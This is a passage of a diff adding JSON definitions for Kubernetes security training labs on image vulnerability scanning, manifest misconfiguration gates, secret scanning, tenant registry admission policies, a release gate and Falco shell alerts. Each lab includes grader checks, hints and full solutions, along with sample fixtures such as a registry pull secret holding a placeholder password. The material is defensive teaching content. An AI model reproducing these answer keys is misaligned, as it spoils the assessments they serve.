+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: platform\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: cache\n  namespace: platform\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: cache\n  template:\n    metadata:\n      labels:\n        app: cache\n    spec:\n      containers:\n      - name: cache\n        image: redis:6.0\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: jobs\n  namespace: platform\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: jobs\n  template:\n    metadata:\n      labels:\n        app: jobs\n    spec:\n      containers:\n      - name: jobs\n        image: python:3.9\n        command: [\"sleep\", \"infinity\"]\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: api\n  namespace: platform\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: api\n  template:\n    metadata:\n      labels:\n        app: api\n    spec:\n      containers:\n      - name: api\n        image: node:16\n        command: [\"node\", \"server.js\"]\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "Each workload keeps its software",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "cache",
+            "query": "spec.template.spec.containers[0].image",
+            "namespace": "platform",
+            "matches": "^redis:"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "jobs",
+            "query": "spec.template.spec.containers[0].image",
+            "namespace": "platform",
+            "matches": "^python:"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.containers[0].image",
+            "namespace": "platform",
+            "matches": "^node:"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The namespace is clean",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "trivy k8s --include-namespaces platform --severity HIGH,CRITICAL --format json -q | jq '[.Resources[].Results[].Vulnerabilities[]?] | length'",
+            "matches": "^0$"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "cache",
+            "query": "status.readyReplicas",
+            "namespace": "platform",
+            "equals": 1
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "jobs",
+            "query": "status.readyReplicas",
+            "namespace": "platform",
+            "equals": 1
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "status.readyReplicas",
+            "namespace": "platform",
+            "equals": 1
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`trivy image -q --severity HIGH,CRITICAL <candidate>` shows what each candidate would leave behind.",
+        "cost": 5
+      },
+      {
+        "text": "`kubectl set image deploy/<name> -n platform <container>=<image>`; the container names match the Deployment names.",
+        "cost": 5
+      },
+      {
+        "text": "Slim and Alpine variants drop compilers, shells' extras and hundreds of packages you do not run.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "trivy image -q --severity HIGH,CRITICAL redis:7.4-alpine",
+      "kubectl set image deploy/cache -n platform cache=redis:7.4-alpine",
+      "kubectl set image deploy/jobs -n platform jobs=python:3.12-slim",
+      "kubectl set image deploy/api -n platform api=node:22-alpine",
+      "trivy k8s --include-namespaces platform --severity HIGH,CRITICAL --report summary -q"
+    ],
+    "explanation": "Most container CVEs live in packages the application never uses: compilers, documentation tools, extra libraries and shells in general-purpose base images. Moving to `-slim`, Alpine, distroless or Chainguard-style minimal images removes them, which reduces scanner noise, image size and the tools available to an attacker.\n\nCheck compatibility when switching base families: Alpine uses musl instead of glibc, and some native extensions behave differently. Pin the new image by digest once it is validated.",
+    "references": [
+      "https://kubernetes.io/docs/concepts/security/security-checklist/#images",
+      "https://trivy.dev/latest/docs/target/kubernetes/"
+    ]
+  },
+  {
+    "id": "lab-167",
+    "number": 167,
+    "title": "Gate Manifests on Misconfigurations",
+    "domain": 5,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "supply-chain",
+      "trivy",
+      "ci",
+      "misconfiguration"
+    ],
+    "summary": "Make a manifest scan fail the pipeline on HIGH and CRITICAL misconfigurations, then fix the manifests it catches.",
+    "scenario": "`/root/ci/lint.sh DIR` runs `trivy config` on a directory of manifests but never fails.\n\n1. Fix the script so it exits `1` when the directory has **HIGH or CRITICAL** misconfigurations and `0` otherwise. `/root/ci/samples` contains a known-bad manifest you can test with.\n2. Fix `/root/ci/manifests/storefront.yaml` so the gate passes for `/root/ci/manifests`. The container must have a read-only root filesystem and must not be privileged.",
+    "setup": {
+      "files": [
+        {
+          "path": "/root/ci/lint.sh",
+          "content": "#!/bin/bash\n# CI gate for Kubernetes manifests. Usage: lint.sh DIR\ntrivy config -q \"$1\"\n",
+          "mode": "755"
+        },
+        {
+          "path": "/root/ci/manifests/storefront.yaml",
+          "content": "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: storefront\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: storefront\n  template:\n    metadata:\n      labels:\n        app: storefront\n    spec:\n      containers:\n      - name: storefront\n        image: nginx:1.27-alpine\n        securityContext:\n          privileged: true\n"
+        },
+        {
+          "path": "/root/ci/samples/sample.yaml",
+          "content": "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: sample\n  namespace: ci\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: sample\n  template:\n    metadata:\n      labels:\n        app: sample\n    spec:\n      hostPID: true\n      containers:\n      - name: sample\n        image: busybox:1.36\n        command: [\"sleep\", \"infinity\"]\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The gate fails on HIGH/CRITICAL findings",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "/root/ci/lint.sh /root/ci/samples >/dev/null 2>&1; echo $?",
+            "matches": "^1$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/ci/lint.sh",
+            "pattern": "--exit-code[ =]1"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The storefront manifest passes",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "/root/ci/lint.sh /root/ci/manifests >/dev/null 2>&1; echo $?",
+            "matches": "^0$"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/root/ci/manifests/storefront.yaml",
+            "query": "spec.template.spec.containers[0].securityContext.readOnlyRootFilesystem",
+            "equals": true
+          },
+          {
+            "type": "yamlPath",
+            "path": "/root/ci/manifests/storefront.yaml",
+            "query": "spec.template.spec.containers[0].securityContext.privileged",
+            "absent": true
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`trivy config --severity HIGH,CRITICAL --exit-code 1 DIR`.",
+        "cost": 10
+      },
+      {
+        "text": "`trivy config -q /root/ci/manifests` lists the IDs: `AVD-KSV-0017` (privileged) and `AVD-KSV-0014` (root filesystem not read-only) are HIGH.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "trivy config -q /root/ci/samples",
+      "cat <<'EOF' > /root/ci/lint.sh\n#!/bin/bash\n# CI gate for Kubernetes manifests. Usage: lint.sh DIR\ntrivy config -q --severity HIGH,CRITICAL --exit-code 1 \"$1\"\nEOF",
+      "/root/ci/lint.sh /root/ci/samples; echo exit=$?",
+      "cat <<'EOF' > /root/ci/manifests/storefront.yaml\napiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: storefront\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: storefront\n  template:\n    metadata:\n      labels:\n        app: storefront\n    spec:\n      containers:\n      - name: storefront\n        image: nginx:1.27-alpine\n        securityContext:\n          readOnlyRootFilesystem: true\n          allowPrivilegeEscalation: false\nEOF",
+      "/root/ci/lint.sh /root/ci/manifests; echo exit=$?"
+    ],
+    "explanation": "`trivy config` applies the same misconfiguration checks as its Kubernetes scanner to files: manifests, Helm output, Dockerfiles and Terraform. As with image scanning, it only protects anything when a failing result stops the pipeline.\n\nPick the gate threshold deliberately: HIGH and CRITICAL catch privilege and isolation problems; lower severities are better surfaced as review comments until the codebase is clean enough to enforce them.",
+    "references": [
+      "https://trivy.dev/latest/docs/scanner/misconfiguration/",
+      "https://avd.aquasec.com/misconfig/kubernetes/"
+    ]
+  },
+  {
+    "id": "lab-168",
+    "number": 168,
+    "title": "Find Secrets Baked into Images",
+    "domain": 5,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "supply-chain",
+      "trivy",
+      "secrets",
+      "images"
+    ],
+    "summary": "Scan running images for embedded credentials and roll the affected workloads to clean releases.",
+    "scenario": "A leaked GitHub token was traced back to a container image. Check every Deployment in namespace `web`.\n\n1. Scan the images with trivy's **secret** scanner. Write each image reference that contains a secret to `/root/leaky-images.txt`, one per line, sorted.\n2. Roll `frontend` to `registry.corp.example.com/shop/frontend:1.4.0` and `report` to `registry.corp.example.com/tools/report:1.0.0`, which were rebuilt without the files. Both must be ready.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: web\n",
+        "apiVersion: v1\nkind: Secret\nmetadata:\n  name: corp-pull\n  namespace: web\ntype: kubernetes.io/dockerconfigjson\nstringData:\n  .dockerconfigjson: \"{\\\"auths\\\": {\\\"registry.corp.example.com\\\": {\\\"username\\\": \\\"robot-k8s-pull\\\", \\\"password\\\": \\\"Zq8u4Kp2vW7tR1xe\\\", \\\"auth\\\": \\\"cm9ib3QtazhzLXB1bGw6WnE4dTRLcDJ2Vzd0UjF4ZQ==\\\"}}}\"\n",
+        "apiVersion: v1\nkind: ServiceAccount\nmetadata:\n  name: default\n  namespace: web\nimagePullSecrets:\n- name: corp-pull\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: frontend\n  namespace: web\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: frontend\n  template:\n    metadata:\n      labels:\n        app: frontend\n    spec:\n      containers:\n      - name: frontend\n        image: registry.corp.example.com/shop/frontend:1.3.9\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: report\n  namespace: web\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: report\n  template:\n    metadata:\n      labels:\n        app: report\n    spec:\n      containers:\n      - name: report\n        image: registry.corp.example.com/tools/report:0.9.0\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: api\n  namespace: web\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: api\n  template:\n    metadata:\n      labels:\n        app: api\n    spec:\n      containers:\n      - name: api\n        image: registry.corp.example.com/shop/api:3.2.1\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The leaky images are listed",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/leaky-images.txt",
+            "matches": "^registry\\.corp\\.example\\.com/shop/frontend:1\\.3\\.9\\nregistry\\.corp\\.example\\.com/tools/report:0\\.9\\.0\\n?$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The workloads run clean images",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "frontend",
+            "query": "spec.template.spec.containers[0].image",
+            "namespace": "web",
+            "equals": "registry.corp.example.com/shop/frontend:1.4.0"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "report",
+            "query": "spec.template.spec.containers[0].image",
+            "namespace": "web",
+            "equals": "registry.corp.example.com/tools/report:1.0.0"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "frontend",
+            "query": "status.readyReplicas",
+            "namespace": "web",
+            "equals": 1
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "report",
+            "query": "status.readyReplicas",
+            "namespace": "web",
+            "equals": 1
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`trivy image --scanners secret <image>` scans every file in the image's layers for known credential formats.",
+        "cost": 5
+      },
+      {
+        "text": "`--exit-code 1` makes it easy to loop: `trivy image -q --scanners secret --exit-code 1 $i >/dev/null 2>&1 || echo $i`.",
+        "cost": 10
+      },
+      {
+        "text": "The output shows which layer added the file, which tells the team which Dockerfile line to fix.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "for i in $(kubectl get deploy -n web -o jsonpath='{.items[*].spec.template.spec.containers[0].image}'); do trivy image -q --scanners secret --exit-code 1 $i >/dev/null 2>&1 || echo $i; done | sort > /root/leaky-images.txt",
+      "cat /root/leaky-images.txt",
+      "trivy image -q --scanners secret registry.corp.example.com/shop/frontend:1.3.9",
+      "kubectl set image deploy/frontend -n web frontend=registry.corp.example.com/shop/frontend:1.4.0",
+      "kubectl set image deploy/report -n web report=registry.corp.example.com/tools/report:1.0.0",
+      "kubectl get deploy -n web"
+    ],
+    "explanation": "Anything copied into an image is readable by everyone who can pull it, and deleting a file in a later layer does not remove it from the earlier one. Build contexts that include `.env` files, deploy keys or cloud credentials are a common source of leaks.\n\nPrevent it with a `.dockerignore`, multi-stage builds that copy only artifacts, and build secrets (`RUN --mount=type=secret`) that never land in a layer. Detect it by running a secret scanner on every image in CI. When a secret is found, rotate it: removing it from the image does not un-leak it.",
+    "references": [
+      "https://trivy.dev/latest/docs/scanner/secret/",
+      "https://docs.docker.com/build/building/secrets/"
+    ]
+  },
+  {
+    "id": "lab-169",
+    "number": 169,
+    "title": "Per-Tenant Registry Allow-Lists with Policy Parameters",
+    "domain": 5,
+    "difficulty": "expert",
+    "xp": 500,
+    "timeLimitMinutes": 35,
+    "tags": [
+      "supply-chain",
+      "admission",
+      "validatingadmissionpolicy",
+      "multi-tenancy"
+    ],
+    "summary": "Write one admission policy whose allowed registries come from a ConfigMap in each tenant namespace.",
+    "scenario": "Tenants (namespaces labelled `tenant=true`) need different registry allow-lists, but the platform team wants a single policy.\n\n1. Create a `ValidatingAdmissionPolicy` `tenant-registries` with `paramKind` `v1/ConfigMap`. Its parameter's `data.registries` is a comma-separated list of registry prefixes (for example `registry.corp.example.com,docker.io/library`). Deny pods if any container or init container image does not start with one of them followed by `/`. Message (use `messageExpression`): `images must come from: ` followed by the list.\n2. Bind it (`tenant-registries`, `Deny`) to tenant namespaces, reading the ConfigMap `allowed-registries` **from the namespace of the request**. A tenant without that ConfigMap must be denied everything.\n3. Create the parameters: `team-a` allows only `registry.corp.example.com`; `team-b` allows `registry.corp.example.com` and `docker.io/library`. `team-c` gets none.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: team-a\n  labels:\n    tenant: \"true\"\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: team-b\n  labels:\n    tenant: \"true\"\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: team-c\n  labels:\n    tenant: \"true\"\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ops\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The policy and binding read per-namespace parameters",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "ValidatingAdmissionPolicy",
+            "name": "tenant-registries",
+            "query": "spec.paramKind.kind",
+            "equals": "ConfigMap"
+          },
+          {
+            "type": "resourceField",
+            "kind": "ValidatingAdmissionPolicyBinding",
+            "name": "tenant-registries",
+            "query": "spec.paramRef.name",
+            "equals": "allowed-registries"
+          },
+          {
+            "type": "resourceField",
+            "kind": "ValidatingAdmissionPolicyBinding",
+            "name": "tenant-registries",
+            "query": "spec.paramRef.namespace",
+            "absent": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "ValidatingAdmissionPolicyBinding",
+            "name": "tenant-registries",
+            "query": "spec.paramRef.parameterNotFoundAction",
+            "equals": "Deny"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "team-a allows only the corporate registry",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl run t1 -n team-a --image=docker.io/library/nginx:1.27",
+            "contains": "images must come from: registry.corp.example.com"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl delete pod t2 -n team-a --ignore-not-found >/dev/null; kubectl run t2 -n team-a --image=registry.corp.example.com/shop/frontend:1.4.0 --overrides='{\"spec\":{\"initContainers\":[{\"name\":\"init\",\"image\":\"docker.io/library/busybox:1.36\"}]}}'",
+            "contains": "images must come from"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "team-b allows Docker official images too",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl delete pod t3 -n team-b --ignore-not-found >/dev/null; kubectl run t3 -n team-b --image=docker.io/library/nginx:1.27",
+            "contains": "pod/t3 created"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl run t4 -n team-b --image=quay.io/prometheus/node-exporter:v1.8.2",
+            "contains": "images must come from: registry.corp.example.com,docker.io/library"
+          }
+        ]
+      },
+      {
+        "id": "o4",
+        "text": "Tenants without parameters are denied, others unaffected",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl run t5 -n team-c --image=registry.corp.example.com/shop/frontend:1.4.0",
+            "contains": "no params found"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl delete pod t6 -n ops --ignore-not-found >/dev/null; kubectl run t6 -n ops --image=nginx:1.27",
+            "contains": "pod/t6 created"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`paramKind: {apiVersion: v1, kind: ConfigMap}` on the policy; `paramRef: {name: allowed-registries, parameterNotFoundAction: Deny}` on the binding. Without `namespace` in `paramRef`, the parameter is looked up in the request's namespace.",
+        "cost": 15
+      },
+      {
+        "text": "In CEL: `params.data.registries.split(',')` and `variables.images.all(i, variables.allowed.exists(r, i.startsWith(r + '/')))`.",
+        "cost": 10
+      },
+      {
+        "text": "Short names like `nginx:1.27` do not start with `docker.io/library/`: tenants must use fully qualified references.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /root/tenant-registries.yaml\napiVersion: admissionregistration.k8s.io/v1\nkind: ValidatingAdmissionPolicy\nmetadata:\n  name: tenant-registries\nspec:\n  failurePolicy: Fail\n  paramKind:\n    apiVersion: v1\n    kind: ConfigMap\n  matchConstraints:\n    resourceRules:\n    - apiGroups: [\"\"]\n      apiVersions: [\"v1\"]\n      operations: [\"CREATE\", \"UPDATE\"]\n      resources: [\"pods\"]\n  variables:\n  - name: allowed\n    expression: \"params.data.registries.split(',')\"\n  - name: images\n    expression: \"object.spec.containers.map(c, c.image) + (has(object.spec.initContainers) ? object.spec.initContainers.map(c, c.image) : [])\"\n  validations:\n  - expression: \"variables.images.all(i, variables.allowed.exists(r, i.startsWith(r + '/')))\"\n    messageExpression: \"'images must come from: ' + params.data.registries\"\n---\napiVersion: admissionregistration.k8s.io/v1\nkind: ValidatingAdmissionPolicyBinding\nmetadata:\n  name: tenant-registries\nspec:\n  policyName: tenant-registries\n  validationActions: [\"Deny\"]\n  paramRef:\n    name: allowed-registries\n    parameterNotFoundAction: Deny\n  matchResources:\n    namespaceSelector:\n      matchLabels:\n        tenant: \"true\"\n---\napiVersion: v1\nkind: ConfigMap\nmetadata:\n  name: allowed-registries\n  namespace: team-a\ndata:\n  registries: registry.corp.example.com\n---\napiVersion: v1\nkind: ConfigMap\nmetadata:\n  name: allowed-registries\n  namespace: team-b\ndata:\n  registries: registry.corp.example.com,docker.io/library\nEOF",
+      "kubectl apply -f /root/tenant-registries.yaml",
+      "kubectl run t1 -n team-a --image=docker.io/library/nginx:1.27",
+      "kubectl run t5 -n team-c --image=registry.corp.example.com/shop/frontend:1.4.0"
+    ],
+    "explanation": "Parameter resources separate policy *logic* from policy *data*. The CEL expression is written and reviewed once by the platform team; each tenant's allow-list is a ConfigMap (or a custom resource) that can be managed per namespace, possibly by the tenant's own admins under RBAC.\n\n`paramRef` without a namespace resolves the parameter in the namespace of the object being admitted, which is exactly the per-tenant behaviour wanted here. `parameterNotFoundAction: Deny` makes the policy fail closed: a new tenant cannot run anything until someone decides what it may pull.",
+    "references": [
+      "https://kubernetes.io/docs/reference/access-authn-authz/validating-admission-policy/#parameter-resources",
+      "https://kubernetes.io/docs/reference/kubernetes-api/policy-resources/validating-admission-policy-binding-v1/"
+    ]
+  },
+  {
+    "id": "lab-170",
+    "number": 170,
+    "title": "Supply Chain Capstone: Gate a Release",
+    "domain": 5,
+    "difficulty": "expert",
+    "xp": 500,
+    "timeLimitMinutes": 35,
+    "tags": [
+      "supply-chain",
+      "cosign",
+      "trivy",
+      "kube-linter",
+      "capstone"
+    ],
+    "summary": "Combine signature verification, vulnerability and secret scanning, and manifest linting into one release gate.",
+    "scenario": "The release team wants one gate that every image passes before promotion.\n\n1. Fix `/root/release/gate.sh IMAGE` so it exits `0` only when the image is **signed** with `/root/keys/release.pub` **and** trivy finds no **HIGH or CRITICAL** vulnerabilities **or secrets** in it. Otherwise it must exit non-zero.\n2. Run the gate over every image in `/root/release/candidates.txt`. Write the images that pass to `/root/release/approved.txt`, one per line, sorted.\n3. `/root/release/worker.yaml` must use the approved worker image and pass `kube-linter lint` with the default checks. Apply it; the Deployment `worker` in namespace `release` must become ready.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: release\n",
+        "apiVersion: v1\nkind: Secret\nmetadata:\n  name: corp-pull\n  namespace: release\ntype: kubernetes.io/dockerconfigjson\nstringData:\n  .dockerconfigjson: \"{\\\"auths\\\": {\\\"registry.corp.example.com\\\": {\\\"username\\\": \\\"robot-k8s-pull\\\", \\\"password\\\": \\\"Zq8u4Kp2vW7tR1xe\\\", \\\"auth\\\": \\\"cm9ib3QtazhzLXB1bGw6WnE4dTRLcDJ2Vzd0UjF4ZQ==\\\"}}}\"\n",
+        "apiVersion: v1\nkind: ServiceAccount\nmetadata:\n  name: default\n  namespace: release\nimagePullSecrets:\n- name: corp-pull\n"
+      ],
+      "files": [
+        {
+          "path": "/root/keys/release.pub",
+          "content": "-----BEGIN PUBLIC KEY-----\neyJraW5kIjoiY29zaWduLXB1YiIsImtleUlkIjoiY29ycC1yZWxlYXNlLTIwMjYi\nfQ==\n-----END PUBLIC KEY-----\n"
+        },
+        {
+          "path": "/root/release/gate.sh",
+          "content": "#!/bin/bash\n# Release gate. Usage: gate.sh IMAGE\n# Must exit 0 only for images that are safe to promote.\ncosign verify --key /root/keys/release.pub \"$1\"\ntrivy image -q \"$1\"\nexit 0\n",
+          "mode": "755"
+        },
+        {
+          "path": "/root/release/candidates.txt",
+          "content": "registry.corp.example.com/shop/frontend:1.4.0\nregistry.corp.example.com/shop/frontend:1.3.9\nregistry.corp.example.com/shop/api:3.2.1\nregistry.corp.example.com/shop/worker:2.0.0\nregistry.corp.example.com/shop/worker:1.9.3\nregistry.corp.example.com/tools/report:1.0.0\nregistry.corp.example.com/tools/report:0.9.0\n"
+        },
+        {
+          "path": "/root/release/worker.yaml",
+          "content": "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: worker\n  namespace: release\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: worker\n  template:\n    metadata:\n      labels:\n        app: worker\n    spec:\n      containers:\n      - name: worker\n        image: registry.corp.example.com/shop/worker:2.0.0\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The gate rejects unsigned and unsafe images",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "/root/release/gate.sh registry.corp.example.com/shop/frontend:1.4.0 >/dev/null 2>&1; echo $?",
+            "matches": "^0$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "/root/release/gate.sh registry.corp.example.com/shop/worker:2.0.0 >/dev/null 2>&1; echo $?",
+            "matches": "^[1-9][0-9]*$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "/root/release/gate.sh registry.corp.example.com/shop/frontend:1.3.9 >/dev/null 2>&1; echo $?",
+            "matches": "^[1-9][0-9]*$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "/root/release/gate.sh registry.corp.example.com/tools/report:0.9.0 >/dev/null 2>&1; echo $?",
+            "matches": "^[1-9][0-9]*$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The approved list is correct",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/release/approved.txt",
+            "matches": "^registry\\.corp\\.example\\.com/shop/frontend:1\\.4\\.0\\nregistry\\.corp\\.example\\.com/shop/worker:1\\.9\\.3\\nregistry\\.corp\\.example\\.com/tools/report:1\\.0\\.0\\n?$"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The worker manifest is clean and deployed",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kube-linter lint /root/release/worker.yaml >/dev/null 2>&1; echo $?",
+            "matches": "^0$"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/root/release/worker.yaml",
+            "query": "spec.template.spec.containers[0].image",
+            "equals": "registry.corp.example.com/shop/worker:1.9.3"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "worker",
+            "query": "spec.template.spec.containers[0].image",
+            "namespace": "release",
+            "equals": "registry.corp.example.com/shop/worker:1.9.3"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "worker",
+            "query": "status.readyReplicas",
+            "namespace": "release",
+            "equals": 1
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`cosign verify --key /root/keys/release.pub IMG >/dev/null 2>&1 || exit 1` handles the signature part.",
+        "cost": 5
+      },
+      {
+        "text": "`trivy image` scans for vulnerabilities and secrets by default, but only fails with `--exit-code 1`. Add `--severity HIGH,CRITICAL`.",
+        "cost": 10
+      },
+      {
+        "text": "`kube-linter lint /root/release/worker.yaml` lists what to add: a read-only root filesystem, `runAsNonRoot` with a non-root UID, a CPU request and a memory limit.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /root/release/gate.sh\n#!/bin/bash\n# Release gate. Usage: gate.sh IMAGE\n# Must exit 0 only for images that are safe to promote.\ncosign verify --key /root/keys/release.pub \"$1\" >/dev/null 2>&1 || exit 1\ntrivy image -q --scanners vuln,secret --severity HIGH,CRITICAL --exit-code 1 \"$1\" >/dev/null 2>&1 || exit 1\nexit 0\nEOF",
+      "for i in $(cat /root/release/candidates.txt); do /root/release/gate.sh $i && echo $i; done | sort > /root/release/approved.txt",
+      "cat /root/release/approved.txt",
+      "kube-linter lint /root/release/worker.yaml",
+      "cat <<'EOF' > /root/release/worker.yaml\napiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: worker\n  namespace: release\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: worker\n  template:\n    metadata:\n      labels:\n        app: worker\n    spec:\n      securityContext:\n        runAsNonRoot: true\n        runAsUser: 10001\n      containers:\n      - name: worker\n        image: registry.corp.example.com/shop/worker:1.9.3\n        securityContext:\n          readOnlyRootFilesystem: true\n          allowPrivilegeEscalation: false\n          capabilities:\n            drop: [\"ALL\"]\n        resources:\n          requests:\n            cpu: 100m\n            memory: 128Mi\n          limits:\n            memory: 256Mi\nEOF",
+      "kube-linter lint /root/release/worker.yaml",
+      "kubectl apply -f /root/release/worker.yaml",
+      "kubectl get deploy worker -n release"
+    ],
+    "explanation": "Each supply chain control answers a different question. A signature proves *who built* the image and that it was not altered since. A vulnerability scan says whether known-bad packages are inside. A secret scan catches credentials that leaked into layers. A manifest linter checks *how* the image will run.\n\nNone of them is sufficient alone: `frontend:1.3.9` was signed by the right team but leaked a token, and `worker:2.0.0` was clean but signed by a build machine's key. Chaining the checks in one gate, and failing closed when any of them fails, is what turns them into a policy.",
+    "references": [
+      "https://docs.sigstore.dev/cosign/verifying/verify/",
+      "https://trivy.dev/latest/docs/configuration/others/#exit-code",
+      "https://docs.kubelinter.io/#/generated/checks"
+    ]
+  },
+  {
+    "id": "lab-171",
+    "number": 171,
+    "title": "Spot an Interactive Shell with Falco",
+    "domain": 6,
+    "difficulty": "easy",
+    "xp": 100,
+    "timeLimitMinutes": 10,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "incident-response"
+    ],
+    "summary": "Read Falco's alerts to find the pod someone opened a terminal in, and remove it.",
+    "scenario": "Falco runs on the node as the systemd service `falco`. The security team was paged because someone opened an **interactive shell** inside one of the pods in namespace `shop`.\n\n1. Find the pod in Falco's output. Write it as `namespace/pod` to `/root/incident/shell.txt`.\n2. The pod is not managed by a controller and may be compromised: delete it. Leave the other pods running.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: shop\n  labels:\n    app: web\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: checkout\n  namespace: shop\n  labels:\n    app: checkout\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: cart\n  namespace: shop\n  labels:\n    app: cart\nspec:\n  containers:\n  - name: app\n    image: redis:7.4-alpine\n"
+      ],
+      "files": [
+        {
+          "path": "/root/incident/",
+          "content": ""
+        }
+      ],
+      "falcoEvents": [
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "d8419629ff8d",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "web",
+          "evt.time": "08:02:13.118204771",
+          "evt.datetime": "2026-01-15T08:02:13.118204771Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "sh",
+          "proc.exepath": "/bin/sh",
+          "proc.cmdline": "sh -c nginx -s reload",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        },
+        {
